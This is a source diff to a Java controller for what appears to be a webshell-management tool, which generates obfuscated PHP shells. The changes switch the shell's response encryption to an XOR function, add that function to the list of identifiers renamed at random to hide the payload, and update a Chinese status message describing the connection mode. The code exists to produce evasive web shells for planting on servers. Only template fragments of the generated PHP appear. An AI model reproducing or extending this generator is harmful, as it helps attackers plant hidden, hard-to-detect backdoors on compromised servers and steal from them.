@@ -157,7 +157,7 @@ public class FreeShellPaneController {
                     this.phpKeyHiderCmb.getSelectionModel().getSelectedIndex() == 0,
                     this.phpJunkChk.isSelected());
             this.phpResultTxt.setText(code);
-            this.phpStatusLabel.setText("生成完成：" + code.length() + " 字节");
+            this.phpStatusLabel.setText("生成完成：" + code.length() + " 字节（连接：脚本类型 php + 加密类型 自定义 + 传输协议 零字直连-xor）");
         } catch (Exception e) {
             this.phpStatusLabel.setText("生成失败：" + e.getMessage());
             e.printStackTrace();
@@ -192,7 +192,7 @@ public class FreeShellPaneController {
                     + "\t$t=rb8(8).pack('N',strlen($hx)).$hx;\n"
                     + "\t$t=$t.rb8(16-(strlen($t)%16));\n"
                     + "\theader('Content-Type: application/json; charset=utf-8');\n"
-                    + "\techo '{\"code\":0,\"ver\":2,\"msg\":\"ok\",\"data\":\"'.bhx(pd7r($t,$kx8hb)).'\"}';\n";
+                    + "\techo '{\"code\":0,\"ver\":2,\"msg\":\"ok\",\"data\":\"'.bhx(xd($t,$kx8hb)).'\"}';\n";
             if (!tpl.contains(encTail)) {
                 throw new Exception("内置 php_univ 模板版本不匹配（响应段未命中）");
             }
@@ -210,7 +210,7 @@ public class FreeShellPaneController {
         }
         if (randVar) {
             // 长名优先 + 词边界替换，防 pd7/pd7r、t/tf 前缀互伤
-            String[] fns = new String[]{"pd7r", "decblk2", "kd128", "isub2", "imc2", "isr2", "ark2", "bhx", "cb64", "tb0", "rl8", "gx8", "rb8", "pd7"};
+            String[] fns = new String[]{"pd7r", "decblk2", "kd128", "isub2", "imc2", "isr2", "ark2", "bhx", "cb64", "tb0", "rl8", "gx8", "rb8", "pd7", "xd"};
             Set<String> used = new HashSet<String>();
             for (String f : fns) {
                 tpl = tpl.replaceAll("\\b" + f + "\\b", java.util.regex.Matcher.quoteReplacement(this.freshName(used)));
